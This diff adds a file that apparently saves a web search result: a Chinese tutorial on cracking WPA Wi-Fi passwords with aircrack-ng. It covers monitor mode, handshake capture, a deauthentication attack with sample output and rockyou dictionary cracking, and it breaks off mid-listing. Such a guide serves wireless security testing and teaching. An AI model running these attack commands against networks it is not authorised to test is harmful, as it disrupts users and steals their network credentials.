@@ -1,0 +1,106 @@
+# WebSearch 完整正文
+# query: packetlife.net wifi pcap samples deauthentication handshake capture download
+# index: 4
+
+一、工具概述
+Aircrack-ng：这是一个用于网络监控、捕获数据包、密钥破解的 Wi-Fi 破解工具集。
+Airmon-ng：将无线网卡置于监控模式。
+Airodump-ng：用于捕获 Wi-Fi 网络的数据包。
+Aireplay-ng：注入网络包进行干扰或欺骗攻击，常用于解除客户端的连接（deauth）。
+Aircrack-ng：通过字典破解捕获到的握手包，获取 Wi-Fi 密码。
+二、详细步骤
+1. 将无线网卡切换为监控模式
+Kali Linux 默认网卡工作在管理模式下（不捕获流量）。使用 airmon-ng 启动监控模式：
+1
+sudo airmon-ng start wlan1
+wlan1 是你的无线网卡接口名称，可以通过 ifconfig 查看。
+如果看到错误提示与进程冲突，可使用以下命令杀死冲突进程：
+1
+sudo airmon-ng check  kill
+2. 扫描周围的 Wi-Fi 网络
+使用 airodump-ng 来扫描周围的 Wi-Fi 网络：
+1
+sudo airodump-ng wlan1
+此命令会显示：
+BSSID：路由器的 MAC 地址。
+PWR：信号强度。
+CH：信道（Channel）。
+ENC：加密类型（如 WPA、WPA2）。
+ESSID：Wi-Fi 网络名称。
+3. 选择目标 Wi-Fi 网络并捕获握手包
+找到目标 Wi-Fi 网络后，记下其 BSSID 和信道，然后运行以下命令开始捕获握手包：
+1
+sudo airodump-ng --bssid [目标BSSID] --channel [信道] -w [保存文件名] wlan0mon
+--bssid 后跟目标 Wi-Fi 的 BSSID。
+--channel 后跟信道号。
+-w 表示保存握手包的文件名。
+例子：
+1
+sudo airodump-ng --bssid DC:65:55:EC:34:A6 --channel 11 -w  /home/smoke/Smoke_LivingRoom_2 .4G wlan1
+这个命令会捕获目标 Wi-Fi 网络上的数据包，直到捕获到握手包。
+4. 强制客户端重新连接（Deauthentication 攻击）
+不要关闭捕获握手包，重新开一个窗口进行攻击
+如果在捕获过程中没有用户连接到 Wi-Fi 或没有获取到握手包，可以使用 aireplay-ng 发送断开（deauth）请求，强制客户端重新连接，以便捕获握手包：
+1
+sudo aireplay-ng --deauth 10 -a [路由器mac地址] -c [客户端mac地址] wlan0mon
+--deauth 10 意思是发送 10 个 deauth 包，10 是可调的数字，代表包的数量。
+-a 路由器 mac 地址 。
+-c 客户端 mac 地址。
+例子：
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+┌──(smoke㉿smoke-gs70-2pc-stealth)-[~]
+└─$  sudo aireplay-ng --deauth 10 -a DC:65:55:EC:34:A6 -c 11:22:33:44:55:66 wlan1 
+[ sudo ] smoke 的密码：
+16:29:01 Waiting  for beacon frame (BSSID: DC:65:55:EC:34:A6) on channel 11
+16:29:02 Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:66] [ 0| 0 ACKs]
+16:29:02 Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:66] [ 0| 0 ACKs]
+16:29:04 Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:66] [ 2| 0 ACKs]
+16:29:04 Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:66] [ 4| 0 ACKs]
+16:29:05 Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:66] [ 0| 0 ACKs]
+16:29:06 Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:66] [ 0| 0 ACKs]
+16:29:07 Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:66] [ 0| 0 ACKs]
+16:29:07 Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:66] [ 2| 0 ACKs]
+16:29:10 Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:66] [ 0| 0 ACKs]
+16:29:12 Sending 64 directed DeAuth (code 7). STMAC: [11:22:33:44:55:66] [ 2| 0 ACKs]
+5. 检查是否成功捕获握手包
+当客户端重新连接时，airodump-ng 窗口的右上角会提示 WPA handshake: [目标BSSID]，表示已成功捕获握手包。握手包会保存在你指定的 .cap 文件中。
+6. 使用字典文件破解 Wi-Fi 密码
+握手包捕获完成后，接下来使用 aircrack-ng 工具来破解 Wi-Fi 密码。你需要一个包含常见密码的字典文件。网络上有很多常用的字典文件，推荐使用 rockyou.txt，它通常位于 /usr/share/wordlists/ 中：
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+┌──(smoke㉿smoke-gs70-2pc-stealth)-[~]
+└─$ ll  /usr/share/wordlists/
+总计 52108
+lrwxrwxrwx 1 root root 26 12月28日 13:21 amass ->  /usr/share/amass/wordlists
+lrwxrwxrwx 1 root root 25 12月28日 13:21 dirb ->  /usr/share/dirb/wordlists
+lrwxrwxrwx 1 root root 30 12月28日 13:21 dirbuster ->  /usr/share/dirbuster/wordlists
+lrwxrwxrwx 1 root root 35 12月28日 13:21 dnsmap.txt ->  /usr/share/dnsmap/wordlist_TLAs .txt
+lr...
